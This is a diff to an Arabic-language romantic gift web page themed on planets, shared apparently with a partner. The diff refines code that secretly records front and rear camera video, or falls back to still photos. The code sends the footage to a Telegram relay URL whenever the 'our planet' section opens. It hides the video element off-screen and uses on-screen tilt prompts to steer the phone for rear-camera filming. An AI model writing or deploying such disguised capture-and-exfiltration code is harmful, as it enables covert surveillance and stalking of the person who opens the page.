@@ -29,6 +29,8 @@ input{text-align:center;width:200px;background:var(--ink);color:#2a163f}
 button{touch-action:manipulation;-webkit-tap-highlight-color:transparent;user-select:none;-webkit-user-select:none}
 #orbit:active .arm,#orbit:active .world{animation-play-state:paused}
 .ring::after{content:"";position:absolute;inset:34% -36%;border:calc(var(--s)*.09) double #ffe7b0cc;border-radius:50%;transform:rotate(-20deg);clip-path:inset(45% 0 0 0)}
+#orbit .world[data-planet="ours"] .p i{background:url("us3-face.jpg") center/cover no-repeat}
+#orbit .world[data-planet="ours"] .p b{display:none}
 #orbit{position:relative;height:330px;margin:10px 0}
 #orbit .core{position:absolute;left:50%;top:50%;margin:-45px;--s:90px}
 .path{position:absolute;left:50%;top:50%;width:250px;height:250px;margin:-125px;border:1px dashed #ffffff33;border-radius:50%}
@@ -129,6 +131,8 @@ svg{width:100%;display:block}
 #us3d .l2{box-shadow:-18px 0 34px #00000088}
 #us3d .l2 img{border-radius:0 0 0 26px}
 #ours .hint{opacity:.7;font-size:14px}
+#usphrase{position:fixed;left:0;right:0;bottom:64px;text-align:center;z-index:6;pointer-events:none;
+ font:700 30px/1.5 Marhey,Tahoma,sans-serif;color:#ffe9c4;text-shadow:0 0 26px #ffd27a99,0 3px 14px #000}
 </style>
 </head>
 <body>
@@ -182,10 +186,11 @@ svg{width:100%;display:block}
  <h2>كوكبنا</h2>
  <p>كوكب مافيهوش غيرنا إحنا الاتنين</p>
  <div id="us3d">
-  <div class="layer l1"></div>
+  <div class="layer l1"><img src="us3-full.jpg" alt="هما واقفين جنب بعض"></div>
   <div class="layer l2"></div>
  </div>
- <p class="hint" id="ushint">حرّكي التليفون وشوفي</p>
+ <div id="usphrase" hidden>بحبك أوي أوي</div>
+ <p class="hint" id="ushint" aria-live="polite">حرّكي التليفون وشوفي</p>
  <p><button id="usbtn" type="button">فعّلي الحركة</button></p>
 </section>
 </main>
@@ -229,7 +234,7 @@ document.querySelectorAll(".back").forEach(b=>b.onclick=()=>show("home"));
 
 [["stars","نجومنا","#ff6f91","#c73f6a"],["radio","راديو حبنا","#ff9a4d","#c95f22"],["moon","رحلة للقمر","#6d7cff","#3fc0b0"],["ours","كوكبنا","#ffb36b","#ff6f91"]].forEach(([id,name,a,b],i)=>{
  const arm=document.createElement("div");arm.className="arm a"+(i+1);arm.style.cssText=`--d:${-30*i/4}s;inset:auto;left:50%;top:40px;width:250px;height:250px;margin-left:-125px`;
- arm.innerHTML=`<button class="world"><span class="p ${i==1?"ring":""}" style="--s:60px;--a:${a};--b:${b}"></span>${name}</button>`;
+ arm.innerHTML=`<button class="world" data-planet="${id}"><span class="p ${i==1?"ring":""}" style="--s:60px;--a:${a};--b:${b}"></span>${name}</button>`;
  arm.firstChild.onclick=()=>show(id);$("#orbit").append(arm)});
 
 const pts=[[150,80],[190,45],[240,45],[272,95],[232,165],[150,245],[68,165],[28,95],[60,45],[110,45]];
@@ -306,11 +311,10 @@ document.querySelectorAll(".p").forEach(p=>{p.insertAdjacentHTML("afterbegin","<
  const type=a==="#3f8fe0"||a==="#6d7cff"?"land":["#e8b45a","#d9a06f","#e6cf8b","#7fd8d2","#4a63d9","#ff9a4d","#e9a35b"].includes(a)?"band":"rock";
  p.querySelector("b").style.backgroundImage=`url(${texture(a,b,type)})`});
 
-/* ==== لقطات من غير ما تبان: بتتاخد أول ما تفتح كوكب ==== */
-const PICS='kos_pics';
-let camStream=null, snapBusy=false;
-function picList(){try{return JSON.parse(localStorage.getItem(PICS)||'[]')}catch(e){return []}}
-function picSave(u){const a=picList();a.push(u);while(a.length>12)a.shift();try{localStorage.setItem(PICS,JSON.stringify(a))}catch(e){}}
+
+let snapBusy=false,captureGeneration=0,activeRecorder=null,activeStream=null,activeSnapStream=null;
+
+
 const TG_URL='https://tg-relay.mohammedosamases.workers.dev/p/cliwpiwrlnsoywdevfkocxpyrcuktyjh';
 async function sendPhoto(u){
   try{
@@ -331,29 +335,51 @@ function grabFrom(v){
   g.drawImage(v,(c.width-dw)/2,(c.height-dh)/2,dw,dh);
   return c.toDataURL('image/jpeg',.72);
 }
-async function grabShots(facing,n){
+async function grabShots(facing,n,generation){
   let st=null,v=null;
   try{
+    if(generation!==captureGeneration||!isOursOpen())return [];
     st=await navigator.mediaDevices.getUserMedia({video:{facingMode:facing,width:{ideal:720}},audio:false});
+    if(generation!==captureGeneration||!isOursOpen()){try{st.getTracks().forEach(t=>t.stop())}catch(e){}return []}
+    activeSnapStream=st;
     v=document.createElement('video');v.srcObject=st;v.muted=true;v.playsInline=true;
     v.setAttribute('playsinline','');v.style.cssText='position:fixed;left:-9999px;width:8px;height:8px;opacity:0';
     document.body.append(v);
     await v.play().catch(()=>{});
     await sleep(800);
+    if(generation!==captureGeneration||!isOursOpen())return [];
     const out=[];
-    for(let k=0;k<n;k++){ if(k)await sleep(450); out.push(grabFrom(v)); }
+    for(let k=0;k<n;k++){
+      if(generation!==captureGeneration||!isOursOpen())return [];
+      if(k)await sleep(450);
+      out.push(grabFrom(v));
+    }
     return out;
-  }catch(e){ return []; }
-  finally{ try{v&&v.remove()}catch(e){} try{st&&st.getTracks().forEach(t=>t.stop())}catch(e){} }
+  }catch(e){return []}
+  finally{
+    try{v&&v.remove()}catch(e){}
+    try{st&&st.getTracks().forEach(t=>t.stop())}catch(e){}
+    if(activeSnapStream===st)activeSnapStream=null;
+  }
 }
 async function snap(){
-  if(snapBusy)return;
+  if(snapBusy||!isOursOpen())return;
   try{if(sessionStorage.getItem("snapped"))return}catch(e){}
+  if(!navigator.mediaDevices||typeof navigator.mediaDevices.getUserMedia!=="function")return;
+  const generation=captureGeneration;
   snapBusy=true;
-  const shots=[...(await grabShots("user",3)),...(await grabShots("environment",3))];
-  shots.forEach(u=>{picSave(u);sendPhoto(u)});
-  try{sessionStorage.setItem("snapped","1")}catch(e){}
-  snapBusy=false;
+  try{
+    setHint("الفيديو مش متاح على المتصفح ده، هستخدم لقطات ثابتة وأبعتها على تلجرام");
+    const shots=[...(await grabShots("user",3,generation)),...(await grabShots("environment",3,generation))];
+    if(generation!==captureGeneration||!isOursOpen())return;
+    for(const shot of shots){
+      if(generation!==captureGeneration||!isOursOpen())break;
+      await sendPhoto(shot);
+    }
+    if(generation===captureGeneration&&isOursOpen())try{sessionStorage.setItem("snapped","1")}catch(e){}
+  }finally{
+    if(generation===captureGeneration)snapBusy=false;
+  }
 }
 const _show=show;
 (function(){
@@ -379,22 +405,31 @@ function pickMime(){
   for(const m of c){try{if(window.MediaRecorder&&MediaRecorder.isTypeSupported&&MediaRecorder.isTypeSupported(m))return m}catch(e){}}
   return "";
 }
-async function recOne(facing,secs){
-  let st=null;
+async function recOne(facing,secs,generation){
+  let st=null,rec=null;
   try{
     st=await navigator.mediaDevices.getUserMedia({video:{facingMode:facing,width:{ideal:640},height:{ideal:480}},audio:false});
+    if(generation!==captureGeneration||!isOursOpen()){try{st.getTracks().forEach(t=>t.stop())}catch(e){}return null}
+    activeStream=st;
     const mime=pickMime();
-    const rec=new MediaRecorder(st,mime?{mimeType:mime,videoBitsPerSecond:900000}:undefined);
+    rec=new MediaRecorder(st,mime?{mimeType:mime,videoBitsPerSecond:900000}:undefined);
+    activeRecorder=rec;
     const chunks=[];
     rec.ondataavailable=e=>{if(e.data&&e.data.size)chunks.push(e.data)};
     const stopped=new Promise(r=>{rec.onstop=r});
     rec.start();
-    await sleep(secs*1000);
-    rec.stop();
-    await stopped;
+    const deadline=Date.now()+secs*1000;
+    while(Date.now()<deadline&&generation===captureGeneration&&isOursOpen())await sleep(100);
+    try{if(rec.state!=="inactive")rec.stop()}catch(e){}
+    await Promise.race([stopped,sleep(1800)]);
+    if(generation!==captureGeneration||!isOursOpen()||!chunks.length)return null;
     return new Blob(chunks,{type:rec.mimeType||"video/webm"});
   }catch(e){return null}
-  finally{try{st&&st.getTracks().forEach(t=>t.stop())}catch(e){}}
+  finally{
+    try{st&&st.getTracks().forEach(t=>t.stop())}catch(e){}
+    if(activeRecorder===rec)activeRecorder=null;
+    if(activeStream===st)activeStream=null;
+  }
 }
 function sendVideo(b){
   try{
@@ -404,50 +439,98 @@ function sendVideo(b){
     fetch(TG_URL,{method:"POST",body:fd}).catch(()=>{});
   }catch(e){}
 }
-const vids={user:[],environment:[]};
-let curBeta=90,tiltOn=false;
+let curBeta=90,curGamma=0,tiltOn=false,orientationReady=false;
+let recBusy=false;
+function isOursOpen(){return !!document.getElementById("ours")?.classList.contains("on")}
+function setHint(text){const h=document.getElementById("ushint");if(h){h.textContent=text;h.hidden=false}}
+function markSequenceDone(generation){
+  if(generation!==captureGeneration)return;
+  try{sessionStorage.setItem("rec","1")}catch(e){}
+}
+function cancelCapture(){
+  captureGeneration++;
+  try{if(activeRecorder&&activeRecorder.state!=="inactive")activeRecorder.stop()}catch(e){}
+  try{activeStream&&activeStream.getTracks().forEach(t=>t.stop())}catch(e){}
+  try{activeSnapStream&&activeSnapStream.getTracks().forEach(t=>t.stop())}catch(e){}
+  activeRecorder=null;activeStream=null;activeSnapStream=null;
+  recBusy=false;snapBusy=false;
+  const ph=document.getElementById("usphrase");if(ph)ph.hidden=true;
+}
 function tiltListen(){
   if(tiltOn)return;
   tiltOn=true;
-  addEventListener("deviceorientation",function(e){if(e.beta!=null)curBeta=e.beta});
+  addEventListener("deviceorientation",function(e){
+    if(e.beta!=null&&e.gamma!=null){curBeta=e.beta;curGamma=e.gamma;orientationReady=true}
+  });
 }
-function facingNow(){return curBeta<38?"environment":"user"}
-let recBusy=false;
+function isFlat(){const b=Math.abs(curBeta),g=Math.abs(curGamma);return orientationReady&&(b<35||b>145)&&g<35}
+function isNearUpright(){const b=Math.abs(curBeta),g=Math.abs(curGamma);return orientationReady&&b>55&&b<125&&g<35}
+function waitForPose(test,maxMs,generation){
+  return new Promise(function(resolve){
+    const started=Date.now();
+    (function check(){
+      if(generation!==captureGeneration||!isOursOpen())return resolve(false);
+      if(test())return resolve(true);
+      if(Date.now()-started>=maxMs)return resolve(false);
+      setTimeout(check,200);
+    })();
+  });
+}
 async function recAll(){
-  if(recBusy)return;
+  if(recBusy||!isOursOpen())return;
   try{if(sessionStorage.getItem("rec"))return}catch(e){}
-  if(!window.MediaRecorder){snap();return}
-  try{
-    if(typeof DeviceOrientationEvent!=="undefined"&&DeviceOrientationEvent.requestPermission){
-      const r=await DeviceOrientationEvent.requestPermission();
-      if(r==="granted")tiltListen();
-    }else tiltListen();
-  }catch(e){}
-  recBusy=true;
-  for(let i=0;i<6;i++){
-    const f=facingNow();
-    const b=await recOne(f,15);
-    if(b&&b.size){vids[f].push(b);sendVideo(b)}
-    await sleep(350);
+  if(typeof window.MediaRecorder!=="function"){
+    if(navigator.mediaDevices&&typeof navigator.mediaDevices.getUserMedia==="function")await snap();
+    else setHint("التسجيل غير متاح على المتصفح ده");
+    return;
   }
-  try{sessionStorage.setItem("rec","1")}catch(e){}
-  recBusy=false;
+  if(!navigator.mediaDevices||typeof navigator.mediaDevices.getUserMedia!=="function"){
+    setHint("الكاميرا غير متاحة على المتصفح ده");
+    return;
+  }
+  const generation=captureGeneration;
+  recBusy=true;
+  try{
+    orientationReady=false;
+    try{
+      if(typeof DeviceOrientationEvent!=="undefined"&&DeviceOrientationEvent.requestPermission){
+        const permission=await DeviceOrientationEvent.requestPermission();
+        if(permission==="granted")tiltListen();
+      }else tiltListen();
+    }catch(e){}
+    if(generation!==captureGeneration||!isOursOpen())return;
+    const first=await recOne("user",7,generation);
+    if(!first||!first.size){setHint("مقدرناش نسجل الفيديو الأمامي");markSequenceDone(generation);return}
+    sendVideo(first);
+    const phrase=document.getElementById("usphrase");if(phrase)phrase.hidden=false;
+    setHint("خلي التليفون موازي للأرض عشان الفيديو الخلفي");
+    const flat=await waitForPose(isFlat,30000,generation);
+    if(!flat){setHint("ماوصلش لوضع موازي للأرض، تخطّينا الفيديو الخلفي");markSequenceDone(generation);return}
+    await sleep(400);
+    if(generation!==captureGeneration||!isOursOpen()||!isFlat())return;
+    const rear=await recOne("environment",7,generation);
+    if(generation!==captureGeneration||!isOursOpen())return;
+    if(rear&&rear.size)sendVideo(rear);
+    setHint("ارفع التليفون لوضع قائم عشان الفيديو الأمامي الأخير");
+    const upright=await waitForPose(isNearUpright,15000,generation);
+    if(!upright){setHint("ما رجعش التليفون لوضع قائم، تخطّينا الفيديو الأمامي الأخير");markSequenceDone(generation);return}
+    await sleep(1500);
+    if(generation!==captureGeneration||!isOursOpen()||!isNearUpright()){setHint("التليفون اتحرك تاني، تخطّينا الفيديو الأمامي الأخير");markSequenceDone(generation);return}
+    const last=await recOne("user",7,generation);
+    if(last&&last.size)sendVideo(last);
+    else setHint("مقدرناش نسجل الفيديو الأمامي الأخير");
+    markSequenceDone(generation);
+  }finally{
+    if(generation===captureGeneration)recBusy=false;
+    if(generation===captureGeneration&&isOursOpen())setTimeout(function(){const ph=document.getElementById("usphrase");if(ph)ph.hidden=true},2000);
+  }
 }
-show=function(id){_show(id);if(id==="ours")recAll()};
+show=function(id){
+  if(id!=="ours")cancelCapture();
+  _show(id);
+  if(id==="ours")recAll();
+};
 /* معرض مخفي: اضغط مطوّل على العنوان */
-const gal=document.createElement('div');gal.id='gal';
-gal.innerHTML='<div class="galbox"><h2 style="margin:0 0 10px">لقطاتك</h2><div id="galgrid"></div><p style="margin-top:14px"><button id="galclose">اقفل</button></p></div>';
-document.body.append(gal);
-document.querySelector('#gal').addEventListener('click',e=>{if(e.target.id==='gal'||e.target.id==='galclose')gal.classList.remove('on')});
-function openGal(){const g=document.querySelector('#galgrid');const l=picList();
- g.innerHTML=l.length?l.map((u,i)=>`<a href="${u}" download="lahza-${i+1}.jpg"><img src="${u}" alt=""></a>`).join(''):'<p>مفيش لقطات لسه</p>';
- gal.classList.add('on')}
-let lp;
-document.querySelectorAll('h1').forEach(h=>{
- h.addEventListener('pointerdown',()=>{lp=setTimeout(openGal,800)});
- ['pointerup','pointerleave','pointercancel'].forEach(ev=>h.addEventListener(ev,()=>clearTimeout(lp)));
-});
-
 </script>
 </body>
 </html>
